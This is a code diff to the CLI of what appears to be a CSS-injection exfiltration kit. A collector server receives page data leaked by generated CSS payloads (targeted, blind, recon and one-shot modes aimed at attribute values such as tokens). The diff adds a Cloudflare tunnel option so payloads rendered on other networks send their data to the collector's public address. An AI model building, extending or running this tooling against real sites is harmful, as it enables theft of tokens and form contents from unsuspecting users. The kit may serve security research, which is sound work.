@@ -47,6 +47,14 @@ Commands:
   serve            Run the collector in the foreground
     --port N         Port (default 3000)
     --bind ADDR      Address to listen on (default: all interfaces)
+    --tunnel         Also open a Cloudflare quick tunnel, and use its public
+                     address in payloads, so that pages on other networks can
+                     reach the collector. Needs cloudflared. It forwards requests
+                     from the internet to this machine until serve stops, so get
+                     the user's agreement first. Only the requests payloads make
+                     are accepted, not the API these commands use. If the output
+                     says "tunnelReachable": false, requests to it weren't arriving
+                     yet: wait a minute, or restart serve for a new tunnel.
     --verbose        Log every hit to stderr
 
   payload          Configure targeted mode and write its payload
@@ -109,7 +117,8 @@ Options for every command except serve and blind names:
                    (default $FRAG_SERVER or ${DEFAULT_SERVER})
 Options for every command that writes a payload:
   --collector URL  The collector's address from the browser rendering the
-                   payload, if different (e.g. a public host or tunnel)
+                   payload, if different (default: the tunnel's, if serve was
+                   started with --tunnel)
   --drop-scheme    Leave "http:" or "https:" out of every URL, for a slightly smaller
                    payload (1-5%, up to 9% for 3-char hex). Only works if the target page uses the same scheme as
                    the collector, so never on a file:// page.
@@ -212,8 +221,8 @@ const serverURL = opts => (opts.server === undefined
 function outputOptions(opts) {
   const out = required(opts, 'out');
   const server = serverURL(opts);
-  const collector = opts.collector === undefined ? server : httpURL(opts.collector, '--collector');
-  return { out, server, collector: opts['drop-scheme'] ? P.schemeRelative(collector) : collector };
+  const collector = opts.collector === undefined ? null : httpURL(opts.collector, '--collector');
+  return { out, server, collector, dropScheme: opts['drop-scheme'] };
 }
 
 // --- server access ---------------------------------------------------------------
@@ -257,7 +266,10 @@ async function poll(opts, route, done) {
 
 const print = (data, stream = process.stdout) => stream.write(JSON.stringify(data, null, 2) + '\n');
 
-function writePayload({ out, collector }, css, details) {
+async function writePayload({ out, server, collector, dropScheme }, generate, details) {
+  collector ||= (await api(server, '/api/collector')).tunnel || server;
+  if (dropScheme) collector = P.schemeRelative(collector);
+  const css = generate(collector);
   const summary = { status: 'ok', out: out === '-' ? '-' : path.resolve(out), bytes: Buffer.byteLength(css), collector, ...details };
   if (out === '-') {
     process.stdout.write(css);
@@ -279,21 +291,27 @@ const describeConfig = ({ selector, attribute, tokenLength, charset, windowSize,
 
 // --- commands --------------------------------------------------------------------
 
-function serve(opts) {
-  const port = opts.port === undefined ? 3000 : integer(opts, 'port', 0, 65535);
+async function serve(opts) {
+  const { app, DEFAULT_PORT, listen, expose } = require('../server');
+  const port = opts.port === undefined ? DEFAULT_PORT : integer(opts, 'port', 0, 65535);
   // The server logs with console.log, a line per hit; stdout is for JSON.
   console.log = opts.verbose ? console.error : () => {};
-  const { app } = require('../server');
-  return new Promise((resolve, reject) => {
-    const listener = app.listen(port, opts.bind, () => {
-      const address = listener.address();
-      const any = ['::', '0.0.0.0'].includes(address.address);
-      const host = any ? '127.0.0.1' : address.family === 'IPv6' ? `[${address.address}]` : address.address;
-      print({ status: 'listening', url: `http://${host}:${address.port}`, bind: address.address, pid: process.pid });
-    });
-    listener.once('error', e => reject(new CliError(`cannot listen: ${e.message}`)));
-    listener.once('close', () => resolve(EXIT.ok));
-  });
+  const listener = await listen(app, port, opts.bind)
+    .catch(e => { throw new CliError(`cannot listen: ${e.message}`); });
+  let exposed;
+  if (opts.tunnel) {
+    try {
+      exposed = await expose();
+    } catch (e) {
+      listener.close();
+      throw new CliError(`no tunnel: ${e.message}`);
+    }
+  }
+  const { address, family, port: actual } = listener.address();
+  const any = ['::', '0.0.0.0'].includes(address);
+  const host = any ? '127.0.0.1' : family === 'IPv6' ? `[${address}]` : address;
+  print({ status: 'listening', url: `http://${host}:${actual}`, ...(exposed && { tunnel: exposed.url, tunnelReachable: exposed.reachable }), bind: address, pid: process.pid });
+  return new Promise(resolve => listener.once('close', () => resolve(EXIT.ok)));
 }
 
 async function payload(opts) {
@@ -313,7 +331,7 @@ async function payload(opts) {
     exact: exactFor(opts, 'exact', charset),
     hostMode: oneOf(opts, 'host', ['has', 'sibling'], 'has'),
   });
-  return writePayload(output, P.generateCSS(config, output.collector), describeConfig(config));
+  return writePayload(output, collector => P.generateCSS(config, collector), describeConfig(config));
 }
 
 async function token(opts) {
@@ -348,7 +366,7 @@ async function oneShot(opts) {
     urlExact: exactFor(opts, 'url-exact', urlCharset),
   };
   const { fields } = await api(output.server, '/api/blind/one-shot', cfg);
-  return writePayload(output, B.generateOneShotCSS(fields, cfg, output.collector), {
+  return writePayload(output, collector => B.generateOneShotCSS(fields, cfg, collector), {
     fields: fields.map(({ id, kind, names }) => ({ id, kind, names })),
   });
 }
@@ -358,7 +376,7 @@ async function recon(opts) {
   const targets = listOf(opts, 'targets', B.TARGETS, B.TARGETS);
   // As in the UI, this also takes the server out of one-shot mode.
   await api(output.server, '/api/blind/reset');
-  return writePayload(output, B.generateReconCSS({ targets }, output.collector), { targets });
+  return writePayload(output, collector => B.generateReconCSS({ targets }, collector), { targets });
 }
 
 async function fields(opts) {
@@ -397,7 +415,7 @@ async function extract(opts) {
   if (!specs.length) throw new CliError('recon found no fields that can be extracted', EXIT.failed);
   const picked = specs.map(spec => pickField(spec, found.fields));
   const configured = await api(output.server, '/api/blind', { fields: picked.map(f => ({ ...f, windowSize, exact: Boolean(opts.exact) })) });
-  return writePayload(output, B.generateBlindCSS(configured.fields, output.collector), {
+  return writePayload(output, collector => B.generateBlindCSS(configured.fields, collector), {
     fields: configured.fields.map(({ windowSize: window, ...f }) => ({ ...f, window })),
   });
 }
@@ -421,7 +439,8 @@ function names() {
 
 async function status(opts) {
   const server = serverURL(opts);
-  print({ status: 'ok', server, targeted: describeConfig(await api(server, '/config')) });
+  const { tunnel } = await api(server, '/api/collector');
+  print({ status: 'ok', server, tunnel, targeted: describeConfig(await api(server, '/config')) });
   return EXIT.ok;
 }
 
@@ -434,7 +453,7 @@ async function reset(opts) {
 }
 
 const COMMANDS = {
-  serve: [serve, { port: string, bind: string, verbose: flag }],
+  serve: [serve, { port: string, bind: string, tunnel: flag, verbose: flag }],
   payload: [payload, {
     ...WRITER, selector: string, length: string, attr: string, start: string, end: string,
     charset: string, window: string, exact: flag, host: string,
